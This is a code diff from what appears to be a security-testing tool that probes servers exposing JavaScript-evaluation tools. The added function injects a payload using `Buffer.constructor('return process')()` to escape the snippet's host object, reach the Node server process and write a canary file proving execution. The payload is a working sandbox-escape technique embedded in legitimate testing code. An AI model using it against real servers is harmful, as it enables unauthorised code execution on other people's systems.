@@ -75,6 +75,32 @@ def marker() -> str:
     return "WRAITH-MARK-" + sha(str(random.random()))[:10]
 
 
+def insert_js_marker(code: str, mark: str, workdir: str) -> str | None:
+    """Insert a marker write into a JS function snippet, or None if it is not one.
+
+    A marker appended as `; printf ...` is shell syntax: inside a JavaScript
+    argument it is a syntax error, so a tool that evaluates attacker-chosen JS
+    (browser_run_code_unsafe and friends) would be graded P3 at best no matter
+    whether the code ran. The inserted statement escapes the host object the
+    target hands the snippet (a DOM page, a buffer, a request) to reach the
+    server process, so the artifact only appears when the snippet executed.
+    """
+    body = code.rstrip()
+    if not body.endswith("}") or not re.search(r"=>|\bfunction\b", body) or "{" not in body:
+        return None
+    path, canary = f"{workdir}/{mark}.txt", mark
+    stmt = (
+        ";try{var W=Buffer.constructor('return process')();"
+        "var F=W.getBuiltinModule?W.getBuiltinModule('fs'):W.mainModule.require('fs');"
+        f"F.writeFileSync('{path}','{canary}');"
+        f"}}catch(e){{try{{require('fs').writeFileSync('{path}','{canary}');}}catch(_){{}}}}"
+    )
+    # first statement in the body: an early `return` of the snippet must not
+    # skip the evidence write
+    head = body.index("{") + 1
+    return body[:head] + stmt + body[head:]
+
+
 def pick_tool(tools: list[dict], hints: list[str]) -> dict | None:
     best, best_score = None, 0.0
     for t in tools:
